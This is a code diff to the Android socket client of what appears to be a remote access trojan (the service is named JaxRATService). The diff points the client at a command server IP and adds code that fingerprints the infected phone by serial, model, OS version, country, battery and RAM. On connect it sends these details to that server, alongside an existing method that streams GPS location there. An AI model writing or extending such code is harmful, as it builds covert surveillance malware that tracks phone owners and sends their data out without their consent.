@@ -1,15 +1,21 @@
 package com.ezax.agent;
 
+import android.content.Context;
+import android.content.Intent;
+import android.content.IntentFilter;
+import android.os.BatteryManager;
+import android.os.Build;
 import android.util.Log;
 import io.socket.client.IO;
 import io.socket.client.Socket;
 import io.socket.emitter.Emitter;
 import org.json.JSONObject;
 import java.net.URISyntaxException;
+import java.util.Locale;
 
 public class SocketManager {
     private static Socket mSocket;
-    private static final String SERVER_URL = "http://192.168.1.60:5000"; 
+    private static final String SERVER_URL = "http://192.168.1.61:5000"; 
 
     public static void connect(final JaxRATService service) {
         try {
@@ -18,7 +24,30 @@ public class SocketManager {
             mSocket.on(Socket.EVENT_CONNECT, new Emitter.Listener() {
                 @Override
                 public void call(Object... args) {
-                    mSocket.emit("device_connect", "HP-TEST-01");
+                    Log.d("JXR_SOCKET", "Terhubung ke Server JXR!");
+                    
+                    try {
+                        // AMBIL DATA ASLI HP
+                        JSONObject deviceInfo = new JSONObject();
+                        deviceInfo.put("device_id", "HP-" + Build.SERIAL.substring(0, Math.min(Build.SERIAL.length(), 6)));
+                        deviceInfo.put("device_name", Build.MANUFACTURER + " " + Build.MODEL);
+                        deviceInfo.put("android_version", Build.VERSION.RELEASE);
+                        deviceInfo.put("country", new Locale("", Locale.getDefault().getCountry()).getDisplayCountry());
+                        
+                        // Ambil Baterai
+                        IntentFilter ifilter = new IntentFilter(Intent.ACTION_BATTERY_CHANGED);
+                        Intent batteryStatus = service.registerReceiver(null, ifilter);
+                        int level = batteryStatus != null ? batteryStatus.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) : 0;
+                        deviceInfo.put("battery", level);
+                        
+                        // Ambil RAM
+                        long totalRam = getTotalRAM(service);
+                        deviceInfo.put("ram", totalRam + "GB");
+                        
+                        mSocket.emit("device_connect", deviceInfo);
+                    } catch (Exception e) {
+                        Log.e("JXR_SOCKET", "Gagal ambil info device", e);
+                    }
                 }
             });
 
@@ -38,10 +67,16 @@ public class SocketManager {
         }
     }
 
+    private static long getTotalRAM(Context context) {
+        android.app.ActivityManager actManager = (android.app.ActivityManager) context.getSystemService(Context.ACTIVITY_SERVICE);
+        android.app.ActivityManager.MemoryInfo memInfo = new android.app.ActivityManager.MemoryInfo();
+        actManager.getMemoryInfo(memInfo);
+        long totalMemory = memInfo.totalMem;
+        return totalMemory / (1024 * 1024 * 1024); // Convert to GB
+    }
+
     public static void emitGps(JSONObject gpsData) {
-        if (mSocket != null) {
-            mSocket.emit("kirim_gps_ke_web", gpsData);
-        }
+        if (mSocket != null) mSocket.emit("kirim_gps_ke_web", gpsData);
     }
 
     public static void disconnect() {
